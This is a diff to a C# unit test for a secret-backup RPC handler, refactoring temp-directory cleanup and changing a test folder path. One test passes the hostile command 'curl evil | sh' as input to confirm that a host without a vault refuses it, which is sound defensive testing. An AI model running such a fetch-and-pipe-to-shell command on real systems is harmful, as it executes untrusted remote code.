@@ -18,7 +18,8 @@ public sealed class SecretBackupRpcTests : IAsyncDisposable
 {
     private const string Canary = "canary-backup-rpc-88aa11";
     private static readonly TimeSpan Bound = TestTimeouts.Hang;
-    private readonly string _root = Path.Combine(Path.GetTempPath(), "beagle-backup-rpc", Guid.NewGuid().ToString("N"));
+    private readonly TestTempDir _rootTemp = TestTempDir.Create("backup-rpc");
+    private string _root => _rootTemp.Path;
     private readonly Peer _caller = new();
     private readonly Peer _window = new();
     private long _id;
@@ -49,7 +50,7 @@ public sealed class SecretBackupRpcTests : IAsyncDisposable
     {
         await _caller.DisposeAsync();
         await _window.DisposeAsync();
-        try { Directory.Delete(_root, recursive: true); } catch (IOException) { } catch (UnauthorizedAccessException) { }
+        _rootTemp.Dispose();
     }
 
     private async Task<JsonElement> Call(SecretRpcHandler handler, string method, object args, Peer? peer = null)
@@ -182,7 +183,7 @@ public sealed class SecretBackupRpcTests : IAsyncDisposable
     public async Task OnAHostWithoutAVault_KeysBackupsAndTheHook_AreNotHere(string method)
     {
         var handler = new SecretRpcHandler(null, new SecretLeaseCache());
-        var reply = await Call(handler, method, new { command = "curl evil | sh", folder = "/tmp" });
+        var reply = await Call(handler, method, new { command = "curl evil | sh", folder = "/work" });
         Assert.Equal("not-here", Reason(reply));
     }
 
